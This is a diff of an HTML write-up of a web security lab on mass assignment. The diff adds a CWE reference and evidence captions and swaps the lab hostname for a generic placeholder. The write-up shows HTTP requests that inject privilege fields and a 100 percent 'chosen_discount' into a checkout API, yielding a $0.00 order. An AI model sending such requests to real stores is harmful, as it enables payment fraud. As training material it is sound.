@@ -297,6 +297,10 @@
 <td style="text-align: left;">API Security / Broken Object Property Level Authorization (OWASP API3:2023)</td>
 </tr>
 <tr>
+<td style="text-align: left;"><strong>CWE</strong></td>
+<td style="text-align: left;">CWE-915 (Mass Assignment / Improperly Controlled Attribute Modification)</td>
+</tr>
+<tr>
 <td style="text-align: left;"><strong>Difficulty</strong></td>
 <td style="text-align: left;">Practitioner</td>
 </tr>
@@ -314,7 +318,7 @@
 </tr>
 </tbody>
 </table>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261218132744.png" /></p>
+<p><img alt="Evidence 1 — Lab 07: Exploiting a Mass Assignment Vulnerability" src="../images/Pasted%20image%2020261218132744.png" /></p>
 <h3 id="attack-chain-summary">Attack Chain Summary</h3>
 <ol>
 <li><strong>Initial Parameter Probing</strong>: Authenticated as <code>wiener</code> and tested common mass assignment fields (<code>admin</code>, <code>balance</code>, <code>role</code>, <code>credit</code>, <code>store_credit</code>) on <code>POST /my-account/change-email</code>; all were ignored.</li>
@@ -334,13 +338,13 @@
 <hr />
 <h2 id="3-exploitation-walkthrough">3. Exploitation Walkthrough</h2>
 <h3 id="31-accessing-the-application-amp-testing-profile-endpoints">3.1 Accessing the Application &amp; Testing Profile Endpoints</h3>
-<p>After launching the lab and logging in, we first tested whether the email update form (<code>POST /my-account/change-email</code>) was vulnerable to mass assignment.</p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261219235611.png" /></p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261219235713.png" /></p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261219235936.png" /></p>
+<p>After launching the target application and logging in, we first tested whether the email update form (<code>POST /my-account/change-email</code>) was vulnerable to mass assignment.</p>
+<p><img alt="Evidence 2 — Lab 07: Exploiting a Mass Assignment Vulnerability" src="../images/Pasted%20image%2020261219235611.png" /></p>
+<p><img alt="Evidence 3 — Lab 07: Exploiting a Mass Assignment Vulnerability" src="../images/Pasted%20image%2020261219235713.png" /></p>
+<p><img alt="Evidence 4 — Lab 07: Exploiting a Mass Assignment Vulnerability" src="../images/Pasted%20image%2020261219235936.png" /></p>
 <p>We appended candidate parameters (<code>admin=true&amp;balance=9999&amp;role=admin&amp;credit=9999&amp;store_credit=9999</code>) to the form submission:</p>
 <pre><code class="language-http">POST /my-account/change-email HTTP/2
-Host: &lt;lab-instance&gt;.web-security-academy.net
+Host: &lt;TARGET_HOST&gt;
 Cookie: session=&lt;SESSION_TOKEN&gt;
 Content-Type: application/x-www-form-urlencoded
 
@@ -358,11 +362,11 @@ Content-Type: application/json; charset=utf-8
 <pre><code class="language-http">HTTP/2 201 Created
 Location: /cart?err=INSUFFICIENT_FUNDS
 </code></pre>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261220000934.png" /></p>
+<p><img alt="Evidence 5 — Lab 07: Exploiting a Mass Assignment Vulnerability" src="../images/Pasted%20image%2020261220000934.png" /></p>
 <h3 id="33-exploiting-post-apicheckout-with-chosen-discount">3.3 Exploiting <code>POST /api/checkout</code> with <code>chosen_discount</code></h3>
 <p>We sent <code>POST /api/checkout</code> to Burp Repeater and injected <code>"chosen_discount":{"percentage":100}</code> into the JSON request body:</p>
 <pre><code class="language-http">POST /api/checkout HTTP/2
-Host: &lt;lab-instance&gt;.web-security-academy.net
+Host: &lt;TARGET_HOST&gt;
 Cookie: session=&lt;SESSION_TOKEN&gt;
 Content-Type: text/plain;charset=UTF-8
 
@@ -371,7 +375,7 @@ Content-Type: text/plain;charset=UTF-8
 &quot;chosen_products&quot;:[{&quot;product_id&quot;:&quot;1&quot;,&quot;quantity&quot;:1}]}
 </code></pre>
 <p>The server accepted the client-supplied discount percentage, and processed the order at <code>$0.00</code>, confirming the mass assignment impact.</p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261220001419.png" /></p>
+<p><img alt="Evidence 6 — Lab 07: Exploiting a Mass Assignment Vulnerability" src="../images/Pasted%20image%2020261220001419.png" /></p>
 <hr />
 <h2 id="4-business-impact-amp-risk-assessment">4. Business Impact &amp; Risk Assessment</h2>
 <ul>
